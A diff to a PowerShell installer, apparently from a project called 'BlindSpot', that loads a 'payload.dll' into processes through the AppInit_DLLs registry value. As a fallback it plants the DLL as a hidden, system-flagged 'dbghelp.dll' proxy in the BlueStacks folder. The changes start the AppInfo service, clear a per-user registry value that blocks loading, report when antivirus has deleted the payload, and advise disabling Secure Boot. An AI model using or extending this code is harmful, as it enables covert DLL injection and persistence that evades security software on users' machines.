@@ -27,7 +27,8 @@ param(
     [string]$DllName    = 'msftedit_1.dll',
     [string]$Payload    = 'payload/payload.dll',
     [string]$ConfigFile = 'payload/remote.cfg',
-    [switch]$Uninstall
+    [switch]$Uninstall,
+    [switch]$AllowFolderFallback
 )
 $ErrorActionPreference = 'Stop'
 if (-not $Repo) { $Repo = 'abubakark6838/BlindSpot' }
@@ -178,39 +179,75 @@ Set-AppInit $value
 $loaded = Test-AppInitLoad
 if ($loaded) {
     Write-Host 'AppInit: VERIFIED (test process loaded the DLL)'
-} else {
-    Write-Host 'AppInit: NOT loading on this PC - using the BlueStacks folder instead'
-    # revert our entry, keep foreign ones
-    Set-AppInit (($keep -join ' ').Trim())
 
+    # A leftover manual drop in the BlueStacks folder would load a SECOND copy
+    # next to the AppInit one. Only touch it when its bytes are exactly ours.
     $bs = EmulatorDir
     if ($bs) {
         $proxy = Join-Path $bs 'dbghelp.dll'
-        # Only touch the file when it is absent or already ours (same bytes);
-        # never overwrite a genuine BlueStacks dbghelp.
-        $isOurs = $true
         if (Test-Path $proxy) {
-            $isOurs = ((Get-FileHash $proxy -Algorithm SHA256).Hash -eq (Get-FileHash $tmp -Algorithm SHA256).Hash)
+            try {
+                if ((Get-FileHash $proxy -Algorithm SHA256).Hash -eq (Get-FileHash $tmp -Algorithm SHA256).Hash) {
+                    Retire-Path $proxy
+                    Write-Host 'Purani emulator-folder copy hata di (double load na ho).'
+                }
+            } catch { }
         }
-        if ($isOurs) {
-            Copy-Item -LiteralPath $tmp -Destination $proxy -Force
-            attrib +h +s "$proxy" | Out-Null
-            Write-Host "Fallback installed: $proxy"
-            Write-Host 'BlueStacks ko poora band karke dobara kholo.'
-        } else {
-            Write-Host "BlueStacks folder me pehle se dbghelp.dll hai (hamara nahi) - usko chheda nahi."
-        }
-    } else {
-        Write-Host 'BlueStacks install folder nahi mila (na registry, na running process).'
     }
+} else {
+    Write-Host 'AppInit: NOT loading on this PC'
+    # revert our entry, keep foreign ones
+    Set-AppInit (($keep -join ' ').Trim())
+
+    # AppInfo is the service that applies AppInit_DLLs to new processes.
+    $svc = Get-Service AppInfo -ErrorAction SilentlyContinue
+    if ($svc -and $svc.Status -ne 'Running') {
+        try { Start-Service AppInfo } catch { }
+        $svc = Get-Service AppInfo -ErrorAction SilentlyContinue
+    }
+
+    # A per-user AppInit value can shadow the machine one on some builds.
+    $uKey = 'HKCU:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows'
+    if (Test-Path $uKey) { Remove-ItemProperty $uKey -Name LoadAppInit_DLLs -ErrorAction SilentlyContinue }
+
+    $sb = 'unknown'
+    try { $sb = (Confirm-SecureBootUEFI) } catch { }
 
     Write-Host ''
     Write-Host 'Diagnostics is PC ke liye:'
-    try { Write-Host ("  SecureBoot : " + (Confirm-SecureBootUEFI)) } catch { Write-Host '  SecureBoot : unknown' }
-    Write-Host ("  AppInit    : " + ((Get-ItemProperty $Key -Name AppInit_DLLs -ErrorAction SilentlyContinue).AppInit_DLLs))
-    Write-Host ("  LoadAppInit: " + ((Get-ItemProperty $Key -Name LoadAppInit_DLLs -ErrorAction SilentlyContinue).LoadAppInit_DLLs))
-    Write-Host ("  Payload    : " + $(if (Test-Path $target) { 'present' } else { 'MISSING (antivirus ne hata diya)' }))
-    Write-Host '  Ye output bhejo, phir exact fix pata chalega.'
+    Write-Host ("  SecureBoot      : " + $sb)
+    Write-Host ("  AppInfo service : " + $(if ($svc) { $svc.Status } else { 'missing' }))
+    Write-Host ("  AppInit value   : " + $value)
+    Write-Host ("  LoadAppInit     : " + ((Get-ItemProperty $Key -Name LoadAppInit_DLLs -ErrorAction SilentlyContinue).LoadAppInit_DLLs))
+    Write-Host ("  RequireSigned   : " + ((Get-ItemProperty $Key -Name RequireSignedAppInit_DLLs -ErrorAction SilentlyContinue).RequireSignedAppInit_DLLs))
+    Write-Host ("  Payload file    : " + $(if (Test-Path $target) { 'present' } else { 'MISSING (security software removed it)' }))
+    if ($sb -eq $true) {
+        Write-Host '  => Secure Boot ON: Windows refuses UNSIGNED AppInit DLLs. Secure Boot off (BIOS) ya doosra load path chahiye.'
+    } else {
+        Write-Host '  => AppInfo/Defender/policy dekhna hoga. Yehi output bhejo.'
+    }
+
+    if ($AllowFolderFallback) {
+        # Opt-in only: the visible emulator-folder drop. Never automatic - it is
+        # the path the operator explicitly does NOT want as the default.
+        $bs = EmulatorDir
+        if ($bs) {
+            $proxy = Join-Path $bs 'dbghelp.dll'
+            $isOurs = $true
+            if (Test-Path $proxy) {
+                $isOurs = ((Get-FileHash $proxy -Algorithm SHA256).Hash -eq (Get-FileHash $tmp -Algorithm SHA256).Hash)
+            }
+            if ($isOurs) {
+                Copy-Item -LiteralPath $tmp -Destination $proxy -Force
+                attrib +h +s "$proxy" | Out-Null
+                Write-Host "Fallback installed: $proxy  (BlueStacks restart karo)"
+            } else {
+                Write-Host "BlueStacks folder me pehle se dbghelp.dll hai (hamara nahi) - usko chheda nahi."
+            }
+        } else {
+            Write-Host 'BlueStacks install folder nahi mila.'
+        }
+    }
 }
 Remove-Item -LiteralPath $tmp -Force -ErrorAction SilentlyContinue
 
